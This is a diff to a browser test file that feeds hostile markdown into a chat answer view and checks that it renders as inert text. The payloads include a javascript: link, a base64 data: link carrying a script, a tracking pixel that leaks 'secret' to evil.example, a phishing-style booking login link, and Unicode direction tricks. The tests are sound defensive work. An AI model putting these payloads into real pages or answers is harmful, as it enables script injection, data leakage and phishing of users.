@@ -19,6 +19,8 @@ const HOSTILE = [
   "[click me](javascript:window.__pwned=1)",
   "[data link](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)",
   "![tracking pixel](https://evil.example/pixel.png?leak=secret)",
+  "[Book an interview](https://taaqib-booking.example/login), or paste https://taaqib-booking.example/login",
+  "[Reva AI code](https://github.com/taaqib-masood/smart-hospital-agent)",
   "‮evil text reversed‬ and zero​width",
   "| " + Array.from({ length: 40 }, (_, i) => "c" + i).join(" | ") + " |\n|" + "---|".repeat(40),
   ">".repeat(300) + " deep quote",
@@ -42,6 +44,8 @@ test("a hostile answer renders as inert text and the page stays usable", async (
   expect(await answer.locator("script, iframe, object, embed, img").count(), "no active or loading elements from an answer").toBe(0);
   const hrefs = await answer.locator("a").evaluateAll((as) => as.map((a) => a.getAttribute("href") ?? ""));
   expect(hrefs.filter((h) => /^(javascript|data|vbscript):/i.test(h)), "no script or data links").toEqual([]);
+  expect(hrefs.filter((h) => h.includes("taaqib-booking.example")), "a planted link is plain text, not clickable").toEqual([]);
+  expect(hrefs, "links the agent was given stay clickable").toContain("https://github.com/taaqib-masood/smart-hospital-agent");
   expect(external, "nothing is fetched from a host the answer names").toEqual([]);
   expect(errors).toEqual([]);
   await expect(input(page)).toBeEditable();
